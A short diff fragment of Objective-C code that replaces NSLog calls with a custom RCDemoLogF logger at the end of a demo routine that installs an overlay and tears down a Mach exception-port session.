     ok = 1;
-    NSLog(@"[rc] demo: overlay installed win=%#llx iv=%#llx", win, iv);
+    RCDemoLogF(@"[rc] demo: overlay installed win=%#llx iv=%#llx", win, iv);
 
 out:
     if (s.exPort) {
         if (s.havePending) rc_session_stop(&s, 8000);
         mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
     }
-    NSLog(@"[rc] demo done ok=%d", ok);
+    RCDemoLogF(@"[rc] demo done ok=%d", ok);
     return ok ? 0 : -1;
 }
